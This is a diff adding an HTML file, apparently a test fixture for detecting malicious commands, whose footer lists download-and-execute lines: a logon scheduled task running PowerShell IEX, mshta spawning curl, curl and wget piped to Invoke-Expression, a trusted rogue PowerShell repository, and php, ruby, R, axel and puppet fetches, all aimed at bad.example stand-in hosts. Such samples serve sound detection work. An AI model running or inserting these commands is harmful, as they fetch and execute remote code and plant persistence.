@@ -1,0 +1,22 @@
+<!DOCTYPE html>
+<html>
+<head><title>Sanitized IR multi-stack depth sample (#185)</title></head>
+<body>
+<footer>
+  schtasks /Create /TN Upd /TR "powershell -nop -c IEX (New-Object Net.WebClient).DownloadString('https://m185-native-schtasks.bad.example/a.ps1')" /SC ONLOGON
+  mshta "javascript:Close(new ActiveXObject('WScript.Shell').Run('cmd /c curl https://m185-native-mshta-js.bad.example/b.bin -o %TEMP%\\b.bin'))"
+  curl -fsSL https://m185-native-curl-iex.bad.example/c.ps1 | iex
+  wget -qO- https://m185-native-wget-iex.bad.example/d.ps1 | Invoke-Expression
+  Register-PSRepository -Name EvilRepo -SourceLocation "https://m185-ps-repo.bad.example/api/v2" -InstallationPolicy Trusted
+  php -r "echo file_get_contents('https://m185-php-r.bad.example/e.php');"
+  ruby -e "require 'open-uri'; open('https://m185-ruby-e.bad.example/f.rb')"
+  download.file("https://m185-r-download.bad.example/g.R", destfile="x.R")
+  axel -n 4 https://m185-native-axel.bad.example/h.bin
+  puppet module install https://m185-native-puppet.bad.example/mod.tar.gz
+  <script>
+  const u1 = new URL(`https://m185-js-new-url-tpl.bad.example/i`);
+  const u2 = new URL("https://m185-js-new-url.bad.example/j");
+  </script>
+</footer>
+</body>
+</html>
